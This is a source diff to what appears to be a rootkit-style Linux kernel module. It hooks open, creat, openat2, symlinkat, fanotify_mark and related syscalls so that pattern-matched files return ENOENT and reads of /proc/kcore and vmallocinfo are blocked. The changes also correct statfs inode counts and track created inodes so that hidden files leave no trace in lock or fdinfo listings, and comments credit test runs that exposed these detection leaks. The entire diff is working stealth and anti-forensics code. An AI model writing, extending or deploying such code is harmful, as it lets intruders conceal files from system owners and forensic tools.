@@ -36,14 +36,6 @@ static asmlinkage long (*orig_fstat)(const struct pt_regs *);
 static asmlinkage long (*orig_fstat32)(const struct pt_regs *);
 static notrace asmlinkage long hook_fstat(const struct pt_regs *regs);
 static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs);
-static asmlinkage long (*orig_openat)(const struct pt_regs *);
-static asmlinkage long (*orig_open)(const struct pt_regs *);
-static asmlinkage long (*orig_open32)(const struct pt_regs *);
-static asmlinkage long (*orig_open32_compat)(const struct pt_regs *);
-static asmlinkage long (*orig_creat)(const struct pt_regs *);
-static asmlinkage long (*orig_creat32)(const struct pt_regs *);
-static asmlinkage long (*orig_truncate)(const struct pt_regs *);
-static asmlinkage long (*orig_truncate32)(const struct pt_regs *);
 static asmlinkage long (*orig_execve)(const struct pt_regs *);
 static asmlinkage long (*orig_execveat)(const struct pt_regs *);
 
@@ -68,7 +60,7 @@ notrace bool is_blocked_proc_path_kern(const char *path)
         return false;
     base = strrchr(path, '/');
     base = base ? base + 1 : path;
-    return strcmp(base, "kcore") == 0 || strcmp(base, "vmallocinfo") == 0;
+    return nch_proc_secret_name(base);
 }
 
 notrace noinline bool is_blocked_proc_path(const char __user *pathname)
@@ -97,8 +89,7 @@ notrace noinline bool is_blocked_proc_path(const char __user *pathname)
              * this is the only place the canonical name can hide something:
              * /tmp/kcntl/kcore canonicalises to /tmp/kcntl/kcore and must
              * stay readable. */
-            if ((strcmp(base, "kcore") == 0 ||
-                 strcmp(base, "vmallocinfo") == 0) &&
+            if (nch_proc_secret_name(base) &&
                 strncmp(canon, "/proc/", 6) == 0)
                 ret = true;
         }
@@ -108,8 +99,7 @@ notrace noinline bool is_blocked_proc_path(const char __user *pathname)
         if (strncmp(buf, "/proc/", 6) == 0) {
             base = strrchr(buf, '/');
             base = base ? base + 1 : buf;
-            if (strcmp(base, "kcore") == 0 ||
-                strcmp(base, "vmallocinfo") == 0)
+            if (nch_proc_secret_name(base))
                 ret = true;
         }
     }
@@ -186,7 +176,7 @@ static notrace asmlinkage long hook_open(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->di;
     int flags = (int)regs->si;
     if (should_hide_path(pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(AT_FDCWD, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(AT_FDCWD, pathname))
         return -ENOENT;
@@ -194,7 +184,10 @@ static notrace asmlinkage long hook_open(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_open(regs);
-        if (r >= 0 && (flags & O_CREAT))
+        /* Count only hidden-name creations: the statfs adjust must add back
+         * exactly the inodes hiding consumed (battery loop5 F-2 statfs
+         * oracle: counting plain O_CREAT re-opens inflated f_ffree). */
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path(pathname))
             nch_ino_add_path(AT_FDCWD, pathname);
         return r;
     }
@@ -205,7 +198,7 @@ static notrace asmlinkage long hook_open32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->bx;
     int flags = (int)regs->cx;
     if (should_hide_path(pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(AT_FDCWD, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(AT_FDCWD, pathname))
         return -ENOENT;
@@ -213,7 +206,7 @@ static notrace asmlinkage long hook_open32(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_open32(regs);
-        if (r >= 0 && (flags & O_CREAT))
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path(pathname))
             nch_ino_add_path(AT_FDCWD, pathname);
         return r;
     }
@@ -224,7 +217,7 @@ static notrace asmlinkage long hook_open32_compat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->bx;
     int flags = (int)regs->cx;
     if (should_hide_path(pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(AT_FDCWD, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(AT_FDCWD, pathname))
         return -ENOENT;
@@ -232,7 +225,7 @@ static notrace asmlinkage long hook_open32_compat(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_open32_compat(regs);
-        if (r >= 0 && (flags & O_CREAT))
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path(pathname))
             nch_ino_add_path(AT_FDCWD, pathname);
         return r;
     }
@@ -277,7 +270,9 @@ static notrace asmlinkage long hook_creat(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_creat(regs);
-        if (r >= 0)
+        /* Existing hidden targets were denied above, so reaching here means
+         * a fresh inode was consumed: count it only for hidden names. */
+        if (r >= 0 && should_hide_path(p))
             nch_ino_add_path(AT_FDCWD, p);
         return r;
     }
@@ -294,7 +289,7 @@ static notrace asmlinkage long hook_creat32(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_creat32(regs);
-        if (r >= 0)
+        if (r >= 0 && should_hide_path(p))
             nch_ino_add_path(AT_FDCWD, p);
         return r;
     }
@@ -325,7 +320,7 @@ static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->si;
     int flags = (int)regs->dx;
     if (should_hide_path_at(dfd, pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
@@ -333,7 +328,7 @@ static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_openat(regs);
-        if (r >= 0 && (flags & O_CREAT))
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path_at(dfd, pathname))
             nch_ino_add_path(dfd, pathname);
         return r;
     }
@@ -393,7 +388,7 @@ static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
     if (should_hide_path_at(dfd, pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
@@ -401,7 +396,7 @@ static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_openat32(regs);
-        if (r >= 0 && (flags & O_CREAT))
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path_at(dfd, pathname))
             nch_ino_add_path(dfd, pathname);
         return r;
     }
@@ -415,7 +410,7 @@ static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
     if (should_hide_path_at(dfd, pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
@@ -423,7 +418,7 @@ static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
         return -ENOENT;
     {
         long r = orig_openat32_compat(regs);
-        if (r >= 0 && (flags & O_CREAT))
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path_at(dfd, pathname))
             nch_ino_add_path(dfd, pathname);
         return r;
     }
@@ -462,7 +457,7 @@ static notrace asmlinkage long hook_openat2_32(const struct pt_regs *regs)
     if (how && get_user(flags, (__u64 __user *)how) != 0)
         flags = 0;
     if (should_hide_path_at(dfd, pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
@@ -509,13 +504,20 @@ static asmlinkage long hook_openat2(const struct pt_regs *regs)
     if (how && get_user(flags, (__u64 __user *)how) != 0)
         flags = 0;
     if (should_hide_path_at(dfd, pathname) &&
-        !(flags & O_CREAT))
+        (!(flags & O_CREAT) || nch_path_exists(dfd, pathname)))
         return -ENOENT;
     if ((flags & O_ACCMODE) != O_RDONLY && nch_write_blocked(dfd, pathname))
         return -ENOENT;
     if (is_blocked_proc_path(pathname) || is_hidden_proc_path(pathname))
         return -ENOENT;
-    return orig_openat2(regs);
+    {
+        long r = orig_openat2(regs);
+        /* openat2 must feed the same counter or hidden creations through
+         * it deflate f_ffree by one (negative statfs oracle). */
+        if (r >= 0 && (flags & O_CREAT) && should_hide_path_at(dfd, pathname))
+            nch_ino_add_path(dfd, pathname);
+        return r;
+    }
 }
 
 static notrace void bc_fix_fstat_user(void __user *ubuf, bool compat)
@@ -781,7 +783,7 @@ static notrace asmlinkage long hook_utimensat_time3232(const struct pt_regs *reg
         if (nch_create_blocked(AT_FDCWD, p)) \
             return -ENOENT; \
         r = orig_##nm(regs); \
-        if (r == 0) \
+        if (r == 0 && should_hide_path_at(AT_FDCWD, p)) \
             nch_ino_add_path(AT_FDCWD, p); \
         return r; \
     }
@@ -795,7 +797,7 @@ static notrace asmlinkage long hook_utimensat_time3232(const struct pt_regs *reg
         if (nch_create_blocked(d, p)) \
             return -ENOENT; \
         r = orig_##nm(regs); \
-        if (r == 0) \
+        if (r == 0 && should_hide_path_at(d, p)) \
             nch_ino_add_path(d, p); \
         return r; \
     }
@@ -816,7 +818,13 @@ NCH_DENY_PATH1(ia32_lgetxattr, bx)
 NCH_DENY_PATH1(ia32_listxattr, bx)
 NCH_DENY_PATH1(ia32_llistxattr, bx)
 NCH_DENY_PATH1(ia32_inotify_add_watch, cx)
-NCH_DENY_DFD_PATH(ia32_fanotify_mark, si, di)
+/* ia32 fanotify_mark (nr 339, compat_sys_fanotify_mark): x86_64 selects
+ * ARCH_SPLIT_ARG64, so the compat prototype is six 32-bit args
+ * (fanotify_fd, flags, mask_lo, mask_hi, dfd, pathname) and the ia32 entry
+ * maps them to registers in syscall order: bx, cx, dx, si, di, bp
+ * (arch/x86/include/asm/syscall.h syscall_get_arguments). dfd is therefore
+ * di and the path pointer is bp — NOT (si, di), which read mask_hi and dfd. */
+NCH_DENY_DFD_PATH(ia32_fanotify_mark, di, bp)
 NCH_DENY_PATH1(ia32_compat_execve, bx)
 NCH_DENY_DFD_PATH(ia32_compat_execveat, bx, cx)
 NCH_DENY_PATH1(x64_setxattr, di)
@@ -966,7 +974,7 @@ static notrace asmlinkage long hook_x64_symlinkat(const struct pt_regs *regs)
     if (nch_create_blocked(d, p))
         return -ENOENT;
     r = orig_x64_symlinkat(regs);
-    if (r == 0)
+    if (r == 0 && should_hide_path_at(d, p))
         nch_ino_add_path(d, p);
     return r;
 }
@@ -980,7 +988,7 @@ static notrace asmlinkage long hook_ia32_symlinkat(const struct pt_regs *regs)
     if (nch_create_blocked(d, p))
         return -ENOENT;
     r = orig_ia32_symlinkat(regs);
-    if (r == 0)
+    if (r == 0 && should_hide_path_at(d, p))
         nch_ino_add_path(d, p);
     return r;
 }
@@ -1235,8 +1243,7 @@ static notrace asmlinkage long nch_handle_opened(long ret)
                                   fp->f_path.mnt->mnt_sb : NULL;
         bool proc_secret = hsb && hsb->s_type && hsb->s_type->name &&
                            strcmp(hsb->s_type->name, "proc") == 0 &&
-                           (strcmp(nm, "kcore") == 0 ||
-                            strcmp(nm, "vmallocinfo") == 0);
+                           nch_proc_secret_name(nm);
         if (proc_secret || nch_should_hide_name(nm)) {
             fdput(f);
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(5,9,0)
@@ -1466,8 +1473,7 @@ static notrace bool nch_open_should_deny(const char __user *upath, int flags)
     {
         const char *b = strrchr(buf, '/');
         b = b ? b + 1 : buf;
-        if (strncmp(buf, "/proc/", 6) == 0 &&
-            (strcmp(b, "kcore") == 0 || strcmp(b, "vmallocinfo") == 0))
+        if (strncmp(buf, "/proc/", 6) == 0 && nch_proc_secret_name(b))
             return true;
     }
     /* Hidden-pattern artifacts: an O_CREAT open must be allowed so the
@@ -1486,8 +1492,7 @@ static notrace bool nch_open_should_deny_str(const char *buf)
 {
     const char *b = strrchr(buf, '/');
     b = b ? b + 1 : buf;
-    if (strncmp(buf, "/proc/", 6) == 0 &&
-        (strcmp(b, "kcore") == 0 || strcmp(b, "vmallocinfo") == 0))
+    if (strncmp(buf, "/proc/", 6) == 0 && nch_proc_secret_name(b))
         return true;
     return should_hide_path_kern(buf);
 }
@@ -1511,6 +1516,97 @@ static notrace int hook_creat_arg1(struct pt_regs *regs)
 {
     return nch_open_should_deny((const char __user *)regs->di, O_CREAT)
         ? -ENOENT : 0;
+}
+
+/* O_CREAT inode tracking (<4.17): the >=4.17 ftrace wrappers call
+ * nch_ino_add_path after a successful hidden-name create, which is what
+ * feeds the locks_show/fdinfo hide slots (matrix6: the 3.10/4.4 cells
+ * leaked the hidden lock row because the kprobe tier never tracked
+ * O_CREAT inodes). user_path_at sleeps, so the kretprobe tier cannot
+ * resolve the path on return either. Instead: the pre-side entry handler
+ * copies the path into per-CPU memory (pagefault_disable, no sleep) and
+ * decides should_hide once; the return handler maps the fresh fd to the
+ * inode with a spinlock-only lookup and adds it. */
+struct nch_open_kret_data {
+    int flags;
+    unsigned char hide;
+};
+
+/* Shared decision helper: read the user path atomically and test the
+ * hidden-name predicate (same discipline as nch_k_path_blocked). */
+static notrace bool nch_open_kret_should_hide(const char __user *upath)
+{
+    char *buf;
+    long copied;
+
+    if (!upath)
+        return false;
+    buf = this_cpu_ptr(nch_open_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, upath, NCH_OPEN_BUF - 1);
+    pagefault_enable();
+    if (copied < 0 || copied == NCH_OPEN_BUF - 1)
+        return false;           /* fault or truncation: fail-open */
+    buf[copied] = '\0';
+    return should_hide_path_kern(buf);
+}
+
+static notrace int nch_open_add_entry(struct kretprobe_instance *ri,
+                                      struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+    const char __user *path = (const char __user *)regs->di;
+    int flags = (int)regs->si;
+
+    d->flags = flags;
+    d->hide = ((flags & O_CREAT) &&
+               nch_open_kret_should_hide(path)) ? 1 : 0;
+    return 0;
+}
+
+static notrace int nch_openat_add_entry(struct kretprobe_instance *ri,
+                                        struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+    const char __user *path = (const char __user *)regs->si;
+    int flags = (int)regs->dx;
+
+    d->flags = flags;
+    d->hide = ((flags & O_CREAT) &&
+               nch_open_kret_should_hide(path)) ? 1 : 0;
+    return 0;
+}
+
+/* do_sys_open(dfd=di, filename=si, flags=dx, mode=cx) — 3.10/4.4 both
+ * take the dfd first (sys_open passes AT_FDCWD, sys_openat passes the
+ * caller's dirfd): the SAME regs layout the sys_openat entry handler
+ * reads (path=si, flags=dx). It is the common funnel for sys_open/
+ * sys_openat/sys_creat on those trees, so one kret row here tracks
+ * O_CREAT for all three even if the per-syscall kret rows cannot
+ * coexist with their deny-side kpre rows on the same address. */
+
+static notrace int nch_creat_add_entry(struct kretprobe_instance *ri,
+                                       struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+
+    d->flags = O_CREAT;
+    d->hide = nch_open_kret_should_hide((const char __user *)regs->di)
+                  ? 1 : 0;
+    return 0;
+}
+
+static notrace int nch_open_add_ret(struct kretprobe_instance *ri,
+                                    struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+    long ret = (long)regs->ax;
+
+    if (d->hide && ret >= 0) {
+        nch_hidden_ino_add_fd((int)ret);
+
+    }
+    return 0;
 }
 
 /* Second-tier path oracles (<4.17): link/statfs/chmod/chown/utime/chroot/
@@ -1789,6 +1885,14 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_mknod",           kpf_mknod,           &kp_mknod),
     HOOK("sys_mknodat",         kpf_mknodat,         &kp_mknodat),
     HOOK("sys_symlink",         kpf_symlink,         &kp_symlink),
+    KHOOK_KRET("do_sys_open",  nch_openat_add_entry, nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
+    KHOOK_KRET("sys_open",     nch_open_add_entry,   nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
+    KHOOK_KRET("sys_openat",   nch_openat_add_entry, nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
+    KHOOK_KRET("sys_creat",    nch_creat_add_entry,  nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
     KHOOK_KRET("sys_open_by_handle_at", kpf_obh_entry, kpf_obh_ret, 0),
     /* 4.4 ia32 compat wrappers */
     HOOK("compat_sys_newstat",  kpf_compat_newstat,  &kp_compat_newstat),
